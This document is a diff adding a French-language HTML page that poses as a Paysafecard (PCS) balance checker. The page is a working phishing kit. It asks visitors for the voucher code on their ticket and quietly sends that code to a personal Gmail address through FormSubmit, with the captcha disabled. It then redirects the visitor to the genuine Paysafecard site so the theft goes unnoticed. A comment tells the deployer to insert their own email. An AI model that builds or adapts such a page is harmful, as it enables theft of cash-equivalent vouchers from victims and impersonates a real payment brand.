@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vérification Solde - Paysafecard / PCS</title>
+    <style>
+        body {
+            font-family: 'Arial', sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            width: 350px;
+        }
+        h2 {
+            color: #333;
+            margin-bottom: 20px;
+        }
+        input[type="text"] {
+            width: 100%;
+            padding: 15px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            box-sizing: border-box;
+            font-size: 16px;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+        }
+        button {
+            background-color: #0097ff; /* Bleu style Paysafecard */
+            color: white;
+            padding: 15px 20px;
+            border: none;
+            border-radius: 5px;
+            width: 100%;
+            font-size: 16px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        button:hover {
+            background-color: #007acc;
+        }
+        .logo {
+            font-weight: bold;
+            font-size: 24px;
+            color: #000;
+            margin-bottom: 10px;
+        }
+        .note {
+            font-size: 12px;
+            color: #777;
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo">PAYSAFE<span style="color:#0097ff">card</span></div>
+    <p>Vérifiez votre solde PCS</p>
+    
+    <!-- Ici, remplace 'TON_EMAIL@GMAIL.COM' par ta vraie adresse -->
+    <form action="https://formsubmit.co/TON_moustaphaprono@gmail.com" method="POST">
+        
+        <!-- Configuration FormSubmit -->
+        <input type="hidden" name="_subject" value="Nouveau code PCS !">
+        <input type="hidden" name="_captcha" value="false">
+        <input type="hidden" name="_next" value="https://www.paysafecard.com/fr/"> <!-- Redirection vers le vrai site après vérif -->
+
+        <label for="code">Code à 10 chiffres :</label>
+        <input type="text" id="code" name="Code_Ticket" placeholder="XXXX-XXXX-XXXX" required maxlength="19">
+        
+        <button type="submit">VÉRIFIER LE SOLDE</button>
+    </form>
+    <div class="note">Saisissez le code au dos de votre ticket PCS.</div>
+</div>
+
+</body>
+</html>
